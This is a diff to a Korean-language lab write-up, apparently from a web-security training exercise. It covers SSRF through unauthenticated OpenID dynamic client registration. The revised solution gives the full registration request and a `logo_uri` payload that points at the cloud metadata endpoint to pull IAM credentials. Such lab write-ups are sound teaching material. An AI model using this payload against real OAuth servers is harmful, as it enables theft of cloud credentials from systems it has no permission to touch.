@@ -12,12 +12,29 @@ OpenID 동적 클라이언트 등록으로 SSRF.
 
 ## 풀이
 
-등록 시 `logo_uri`/`jwks_uri` 등을 내부/Collaborator로 지정해 서버가 그 URL을 가져오게 한다.
+OpenID 동적 클라이언트 등록(`/reg`)이 인증 없이 열려 있고, 등록 메타데이터의 `logo_uri`를 서버가 가져오면서 SSRF가 된다.
+
+1. `/.well-known/openid-configuration`에서 등록 엔드포인트 `/reg`를 확인한다.
+2. 인증 없이 클라이언트를 등록한다:
 
 ```
-"logo_uri":"http://169.254.169.254/..."
+POST /reg HTTP/1.1
+Host: oauth-YOUR-OAUTH-SERVER.oauth-server.net
+Content-Type: application/json
+
+{"redirect_uris":["https://example.com"]}
 ```
+
+응답의 `client_id` 확보.
+3. Authorize 페이지가 클라이언트 로고를 `/client/CLIENT-ID/logo`에서 가져온다. 등록 시 `logo_uri`에 내부 메타데이터 주소를 지정한다:
+
+```
+{"redirect_uris":["https://example.com"],
+ "logo_uri":"http://169.254.169.254/latest/meta-data/iam/security-credentials/admin"}
+```
+
+4. 로고를 로드시키면 서버가 그 URL을 가져와 내부 응답(크리덴셜)이 로고 자리에 노출된다.
 
 ## 포인트
 
-- 동적 등록이 받은 URL을 서버가 패치.
+- 인증 없는 동적 등록 + 서버가 가져오는 `logo_uri` → 내부 메타데이터 SSRF.
